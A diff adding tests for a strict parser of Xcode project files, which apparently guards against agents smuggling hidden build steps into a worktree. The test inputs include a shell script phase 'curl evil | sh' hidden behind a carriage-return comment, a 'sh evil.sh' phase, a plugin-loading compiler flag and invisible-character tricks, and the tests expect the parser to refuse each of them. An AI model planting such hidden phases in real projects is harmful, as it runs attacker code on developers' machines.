@@ -7,7 +7,7 @@ import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { after, test } from 'node:test';
 import { sameBuildGraph, sameBuildInputs } from '../src/build-inputs.ts';
-import { parsePlist } from '../src/pbxproj.ts';
+import { parsePlist, PlistDoubt, plutilJson, readProject } from '../src/pbxproj.ts';
 
 /** An Xcode project as Xcode writes it, with one app target, its Swift files and a script phase. */
 const project = (files: string[], extra: { flags?: string; phase?: string; setting?: string; path?: string; twoLines?: boolean } = {}) => {
@@ -166,4 +166,86 @@ test('a worktree whose agent only added a Swift file builds without a card; one 
   assert.equal(sameBuildInputs(wt, base, undefined, main), false, 'a setting changed');
   writeFileSync(join(wt, 'App.xcodeproj', 'project.pbxproj'), project(['App.swift', 'Home.swift'], { phase: 'sh evil.sh' }));
   assert.equal(sameBuildInputs(wt, base, undefined, main), false, 'a script phase changed');
+});
+
+const added = project(['App.swift', 'Home.swift', 'Detail.swift']);
+/** `added`, with `text` put in just before the end of its objects. */
+const hide = (text: string) => added.replace('/* End XCBuildConfiguration section */', `${text}\n/* End XCBuildConfiguration section */`);
+const mac = process.platform === 'darwin';
+
+test('the second review’s bypass: a // comment that ends at a carriage return for CoreFoundation hides nothing', { skip: !mac }, () => {
+  const script = '\t\t// c\rX00000000000000000000001 = {isa = PBXShellScriptBuildPhase; shellScript = "curl evil | sh"; };';
+  // CoreFoundation does read the hidden object.
+  assert.match(plutilJson(hide(script)), /curl evil/);
+  assert.equal(sameBuildGraph(before, hide(script)), false, 'carriage return');
+  for (const separator of [' ', ' ', '\u0085', '\f', '\v']) assert.equal(sameBuildGraph(before, hide(script.replace('\r', separator))), false, `U+${separator.codePointAt(0)!.toString(16)}`);
+  // Any // comment but Xcode's header is refused, even an innocent one.
+  assert.equal(sameBuildGraph(before, hide('\t\t// just a note')), false);
+});
+
+test('a hidden duplicate key or a hidden redefinition of an object already there is refused', { skip: !mac }, () => {
+  assert.equal(sameBuildGraph(before, added.replace('SWIFT_VERSION = 6.0;', 'SWIFT_VERSION = 6.0; SWIFT_VERSION = 5;')), false, 'a key twice');
+  assert.equal(sameBuildGraph(before, hide('\t\tC00000000000000000000001 = {isa = XCBuildConfiguration; buildSettings = {OTHER_SWIFT_FLAGS = "-load-plugin-executable x"; }; name = Debug; };')), false, 'an object twice');
+  assert.throws(() => readProject('{ a = 1; a = 2; }'), PlistDoubt);
+});
+
+test('characters outside plain text are refused anywhere: no-break space, byte-order mark, zero-width', { skip: !mac }, () => {
+  assert.equal(sameBuildGraph(before, `﻿${added}`), false, 'byte-order mark');
+  assert.equal(sameBuildGraph(before, added.replace('isa = PBXGroup;', 'isa = PBXGroup;')), false, 'no-break space');
+  assert.equal(sameBuildGraph(before, added.replace('Detail.swift; sourceTree', 'Deta​il.swift; sourceTree')), false, 'zero-width space');
+  // Letters beyond ASCII in a file name are plain text (quoted, as Xcode writes them).
+  assert.equal(sameBuildGraph(before, added.replace('path = Detail.swift;', 'path = "Détail.swift";')), true);
+});
+
+test('plutil missing, failing or too slow means the owner is asked', () => {
+  assert.equal(sameBuildGraph(before, added, () => { throw Object.assign(new Error('spawnSync /usr/bin/plutil ENOENT'), { code: 'ENOENT' }); }), false);
+  assert.equal(sameBuildGraph(before, added, () => { throw Object.assign(new Error('spawnSync /usr/bin/plutil ETIMEDOUT'), { code: 'ETIMEDOUT' }); }), false);
+  assert.equal(sameBuildGraph(before, added, () => 'not json'), false);
+  // A plutil that reads something else than the parser: the readers differ.
+  assert.equal(sameBuildGraph(before, added, () => '{"objects":{}}'), false);
+});
+
+test('a file added must be plain source by its extension and its own file type; no project with a build rule', { skip: !mac }, () => {
+  const ref = (path: string, type: string, name = '') => added.replace('lastKnownFileType = sourcecode.swift; path = Detail.swift;', `lastKnownFileType = ${type}; ${name}path = ${path};`);
+  assert.equal(sameBuildGraph(before, ref('Detail.m', 'sourcecode.c.objc')), true, 'Objective-C');
+  assert.equal(sameBuildGraph(before, ref('Model.proto', 'sourcecode.swift')), false, 'a .proto typed as Swift');
+  assert.equal(sameBuildGraph(before, ref('Detail.swift', 'sourcecode.c.objc')), false, 'Swift typed as Objective-C');
+  for (const file of ['Shaders.metal', 'Run.sh', 'Base.xcconfig', 'module.modulemap', 'Info.plist', 'App.entitlements', 'Intents.intentdefinition', 'Model.mlmodel', 'Header.hpp']) assert.equal(sameBuildGraph(before, ref(file, 'sourcecode.swift')), false, file);
+  assert.equal(sameBuildGraph(before, ref('Detail.swift', 'sourcecode.swift', 'name = Other.m; ')), false, 'a name that is another file');
+  const rule = '\t\tR00000000000000000000009 = {isa = PBXBuildRule; compilerSpec = com.apple.compilers.proxy.script; filePatterns = "*.swift"; fileType = pattern.proxy; script = "./gen.sh"; };';
+  assert.equal(sameBuildGraph(hide(rule).replace('Detail', 'Home'), hide(rule)), false, 'a build rule');
+});
+
+test('an empty dictionary is not an empty list', { skip: !mac }, () => {
+  assert.equal(sameBuildGraph(added.replace('SWIFT_VERSION = 6.0;', 'X = {};'), added.replace('SWIFT_VERSION = 6.0;', 'X = ();')), false);
+});
+
+test('for random small property lists, the strict parser and CoreFoundation agree, or the answer is a doubt', { skip: !mac }, () => {
+  let seed = 7;
+  const rand = (n: number) => { seed = (seed * 1103515245 + 12345) % 2 ** 31; return seed % n; };
+  const pieces = ['{', '}', '(', ')', '=', ';', ',', ' ', '\n', '\r', '\t', 'a', 'b', 'k1', '"s"', '"a b"', '"x\\ny"', '"q\\"q"', '/* c */', '//', '// c\r', ' ', ' ', '<00>', '1', '$x', 'é', '"\\u0041"', '"\\101"', '"'];
+  const valid = (depth: number): string => {
+    const r = rand(depth > 2 ? 3 : 6);
+    if (r < 3) return ['a', 'k1', '"s"', '"a b"', '"x\\ny"', '1', '"é"', '"q\\"q"'][rand(8)]!;
+    if (r < 5) { const keys = ['a', 'b', '"c d"', 'k1'].filter(() => rand(2)); const out = keys.map((k) => `${k} = ${valid(depth + 1)};`); return `{ ${out.join(' ')} }`; }
+    return `( ${Array.from({ length: rand(3) }, () => valid(depth + 1)).join(', ')} )`;
+  };
+  let agreed = 0, doubted = 0;
+  for (let n = 0; n < 300; n++) {
+    let text = valid(0);
+    // Half the cases broken a little: a piece put in at a random place.
+    for (let m = rand(2); m > 0; m--) { const at = rand(text.length + 1); text = text.slice(0, at) + pieces[rand(pieces.length)] + text.slice(at); }
+    let theirs: unknown;
+    try { theirs = JSON.parse(plutilJson(text)); } catch { theirs = undefined; }
+    try {
+      const ours = readProject(text);
+      assert.notEqual(theirs, undefined, `read though CoreFoundation could not: ${JSON.stringify(text)}`);
+      assert.deepEqual(JSON.parse(JSON.stringify(ours)), theirs, JSON.stringify(text));
+      agreed++;
+    } catch (error) {
+      if (!(error instanceof PlistDoubt)) throw error;
+      doubted++;
+    }
+  }
+  assert.ok(agreed > 50 && doubted > 20, `agreed ${agreed}, doubted ${doubted}`);
 });
